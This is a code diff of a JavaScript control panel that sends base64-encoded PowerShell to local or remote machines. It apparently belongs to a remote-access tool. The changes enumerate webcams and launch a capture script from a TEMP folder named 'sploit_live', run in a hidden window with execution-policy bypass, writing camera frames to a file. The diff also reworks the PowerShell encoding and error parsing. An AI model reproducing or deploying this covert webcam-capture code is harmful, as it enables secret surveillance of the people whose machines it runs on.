@@ -796,18 +796,19 @@ function openDeviceMenu(d){
   sheet(...nodes);
 }
 const encPS=s=>{
-  const bytes=new Uint8Array(s.length*2);
-  for(let i=0;i<s.length;i++){bytes[2*i]=s.charCodeAt(i)&255;bytes[2*i+1]=s.charCodeAt(i)>>8}
-  let out='';for(let i=0;i<bytes.length;i+=3){const n=(bytes[i]<<16)|((bytes[i+1]||0)<<8)|(bytes[i+2]||0);out+='ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'[(n>>18)&63]+'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'[(n>>12)&63]+'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'[(n>>6)&63]+'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'[n&63]}
-  return out;
+  let bin='';
+  for(let i=0;i<s.length;i++){const c=s.charCodeAt(i);bin+=String.fromCharCode(c&255,c>>8)}
+  return btoa(bin);
 };
-const LIVE_LIST=`[Reflection.Assembly]::LoadFrom("C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Runtime.WindowsRuntime.dll") | Out-Null
+const LIVE_LIST=`$ProgressPreference='SilentlyContinue'
+[Reflection.Assembly]::LoadFrom("C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Runtime.WindowsRuntime.dll") | Out-Null
 function AwaitOp($op,[type]$t){$m=[WindowsRuntimeSystemExtensions].GetMethods()|Where-Object{$_.Name -eq 'AsTask' -and $_.IsGenericMethod -and $_.GetParameters().Count -eq 1}|Select-Object -First 1;return $m.MakeGenericMethod($t).Invoke($null,@($op)).GetAwaiter().GetResult()}
 $kind=[Windows.Devices.Enumeration.DeviceClass,Windows.Devices.Enumeration,ContentType=WindowsRuntime]::VideoCapture
 $op=[Windows.Devices.Enumeration.DeviceInformation,Windows.Devices.Enumeration,ContentType=WindowsRuntime]::FindAllAsync($kind)
 $devs=AwaitOp $op ([Windows.Devices.Enumeration.DeviceInformationCollection,Windows.Devices.Enumeration,ContentType=WindowsRuntime])
 foreach($d in $devs){Write-Output ('{0}|{1}|{2}' -f $d.Id,$d.Name,$d.IsEnabled)}`;
 const LIVE_WORKER=`param([string]$CameraId='',[int]$Fps=2,[string]$OutFile='')
+$ProgressPreference='SilentlyContinue'
 [Reflection.Assembly]::LoadFrom("C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Runtime.WindowsRuntime.dll") | Out-Null
 function AwaitAction($op){$m=[WindowsRuntimeSystemExtensions].GetMethods()|Where-Object{$_.Name -eq 'AsTask' -and -not $_.IsGenericMethod -and $_.GetParameters().Count -eq 1}|Select-Object -First 1;$m.Invoke($null,@($op)).GetAwaiter().GetResult()|Out-Null}
 function AwaitFile($op){$m=[WindowsRuntimeSystemExtensions].GetMethods()|Where-Object{$_.Name -eq 'AsTask' -and $_.IsGenericMethod -and $_.GetParameters().Count -eq 1}|Select-Object -First 1;$g=$m.MakeGenericMethod([Windows.Storage.StorageFile,Windows.Storage,ContentType=WindowsRuntime]);return $g.Invoke($null,@($op)).GetAwaiter().GetResult()}
@@ -823,7 +824,12 @@ const runPS=(script,machine,timeout)=>{
   const body={cmd:'powershell -NoProfile -NonInteractive -EncodedCommand '+encPS(script),timeout:timeout||20000};
   if(machine&&machine!=='local')body.machine=machine;
   return call('POST','/api/run',body).then(r=>{
-    if(r.code)throw new Error((r.stderr||r.stdout||'falha no PowerShell').trim().slice(0,300));
+    if(r.code){
+      const raw=r.stderr||r.stdout||'falha no PowerShell';
+      const errs=[...raw.matchAll(/<S S="Error">([\s\S]*?)<\/S>/g)].map(m=>m[1]);
+      const text=(errs.length?errs.join(' '):raw).replace(/_x000D_/g,'').replace(/_x000A_/g,'\n').replace(/_x0000_/g,'').replace(/#< CLIXML/g,'').trim();
+      throw new Error((text||'falha no PowerShell').slice(0,300));
+    }
     return r;
   });
 };
@@ -859,7 +865,7 @@ async function openLive(machine,label){
 async function startLive(machine,sel,img,status,btnStart,btnStop){
   stopLive();btnStart.disabled=true;status.textContent='iniciando…';
   const camera=sel.value||'';
-  const launcher="$camEnc='"+encPS(camera)+"'\n$inner='"+encPS(LIVE_WORKER)+"'\n$script=[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($inner))\n$dir=Join-Path $env:TEMP 'sploit_live'\nNew-Item -ItemType Directory -Path $dir -Force|Out-Null\n$file=Join-Path $dir 'capture.ps1'\n[IO.File]::WriteAllText($file,$script)\n$out=Join-Path $dir 'frame.jpg'\nRemove-Item -LiteralPath $out -Force -ErrorAction SilentlyContinue\n$pargs=@('-NoProfile','-WindowStyle','Hidden','-ExecutionPolicy','Bypass','-File',$file,'-OutFile',$out)\nif($camEnc){$pargs+=@('-CameraId',[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($camEnc)))}\n$p=Start-Process powershell -ArgumentList $pargs -PassThru\nWrite-Output $out\nWrite-Output $p.Id";
+  const launcher="$ProgressPreference='SilentlyContinue'\n$camEnc='"+encPS(camera)+"'\n$inner='"+encPS(LIVE_WORKER)+"'\n$script=[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($inner))\n$dir=Join-Path $env:TEMP 'sploit_live'\nNew-Item -ItemType Directory -Path $dir -Force|Out-Null\n$file=Join-Path $dir 'capture.ps1'\n[IO.File]::WriteAllText($file,$script)\n$out=Join-Path $dir 'frame.jpg'\nRemove-Item -LiteralPath $out -Force -ErrorAction SilentlyContinue\n$pargs=@('-NoProfile','-WindowStyle','Hidden','-ExecutionPolicy','Bypass','-File',$file,'-OutFile',$out)\nif($camEnc){$pargs+=@('-CameraId',[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($camEnc)))}\n$p=Start-Process powershell -ArgumentList $pargs -PassThru\nWrite-Output $out\nWrite-Output $p.Id";
   try{
     const r=await runPS(launcher,machine,20000);
     const lines=r.stdout.split(/\r?\n/).map(x=>x.trim()).filter(Boolean);
